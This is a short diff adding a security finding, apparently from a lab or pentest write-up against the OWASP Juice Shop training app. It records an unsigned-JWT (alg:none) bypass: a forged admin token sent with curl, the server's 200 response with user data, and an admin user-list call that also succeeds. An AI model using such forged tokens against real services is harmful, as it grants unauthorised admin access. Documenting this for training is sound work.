@@ -1,0 +1,30 @@
+### V3 — Unsigned JWT (alg:none, CWE-347)
+$ GET /rest/user/whoami?fields=id,email  (Cookie: token=<alg:none>)
+*   Trying 172.19.0.2:3000...
+* Connected to juiceshop (172.19.0.2) port 3000 (#0)
+> GET /rest/user/whoami?fields=id,email HTTP/1.1
+> Host: juiceshop:3000
+> User-Agent: curl/7.88.1
+> Accept: */*
+> Cookie: token=eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJkYXRhIjp7ImlkIjoxLCJlbWFpbCI6Imp3dG4zZEBqdWljZS1zaC5vcCIsInJvbGUiOiJhZG1pbiJ9LCJpYXQiOjE3OTc3Nzc4NTV9.
+> 
+< HTTP/1.1 200 OK
+< Access-Control-Allow-Origin: *
+< X-Content-Type-Options: nosniff
+< X-Frame-Options: SAMEORIGIN
+< Permissions-Policy: payment=(self)
+< X-Recruiting: /#/jobs
+< Set-Cookie: token=eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJkYXRhIjp7ImlkIjoxLCJlbWFpbCI6Imp3dG4zZEBqdWljZS1zaC5vcCIsInJvbGUiOiJhZG1pbiJ9LCJpYXQiOjE3OTc3Nzc4NTV9.; Path=/
+< Content-Type: application/json; charset=utf-8
+< Content-Length: 46
+< ETag: W/"2e-8Xrm0zcJw5KKWLoMqZ5AZVwz6zs"
+< Vary: Accept-Encoding
+< Date: Sun, 20 Dec 2026 14:44:15 GMT
+< Connection: keep-alive
+< Keep-Alive: timeout=5
+< 
+{ [46 bytes data]
+* Connection #0 to host juiceshop left intact
+{"user":{"id":1,"email":"jwtn3d@juice-sh.op"}}
+$ GET /api/Users (Authorization: Bearer <alg:none>)
+HTTP 200
